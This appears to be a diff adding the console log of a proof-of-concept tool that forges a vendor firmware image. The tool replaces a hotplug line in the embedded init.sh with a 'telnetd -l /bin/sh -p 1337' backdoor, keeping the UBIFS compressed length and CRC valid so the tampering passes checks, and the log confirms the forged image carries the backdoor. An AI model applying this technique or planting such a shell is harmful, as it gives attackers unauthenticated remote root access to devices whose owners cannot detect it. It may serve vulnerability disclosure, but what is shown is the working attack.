@@ -1,0 +1,19 @@
+$ python3 -I poc/forge_program_bin.py _work/unp/package/program.bin _work/unp/rootfs/program/bin/init.sh _work/forge/program.bin --check
+vendor stream reproduced by lzo1x_999_compress: True (2092 bytes)
+compressed lengths seen over 2584 variants: [(2092, 1), (2093, 36), (2094, 311), (2095, 5), (2096, 8), (2097, 7), (2098, 4), (2099, 9), (2100, 6), (2101, 2), (2102, 1), (2104, 2194)]
+UBI volume 0: 385 LEBs; UBIFS data nodes walked: 18953 (compressors {1: 16466, 0: 2487}, 18953 with a valid CRC)
+init.sh block 0: LEB 113 (PEB 115), LEB offset 0x1dab0, file offset 0xe7eab0, node len 2140, compr 1, stream len 2092, size 4096
+vendor   line: 'echo /sbin/mdev > /proc/sys/kernel/hotplug'
+backdoor line: 'telnetd -l /bin/sh -p 1337 ; #=$(uname -r)' (exact stream length found after 2584 variants: True)
+bytes changed in program.bin: 837, file offsets 0xe7eab4..0xe7f078 (inside PEB 115)
+vendor  program.bin md5 0be857bfa193ef3b6b1745a77ca8d6d1 (50724864 bytes)
+forged  program.bin md5 18ac6c3ebe09f93968f5e4f5ff1b5230 (50724864 bytes)
+re-parse of the forged node: len ok=True size ok=True crc ok=True backdoor line present=True vendor line gone=True
+
+$ ubireader_extract_files -o ubifs_check/forged _work/forge/program.bin ; diff of per-file md5 lists (vendor tree vs forged image)
+29c29
+< df88708ae9931181d8d3f5585abd8618  ./bin/init.sh
+---
+> 7b1c1bbb2bbc8f8116e8957a66f7d26f  ./bin/init.sh
+--- line 19 of bin/init.sh inside the forged image:
+telnetd -l /bin/sh -p 1337 ; #=$(uname -r)
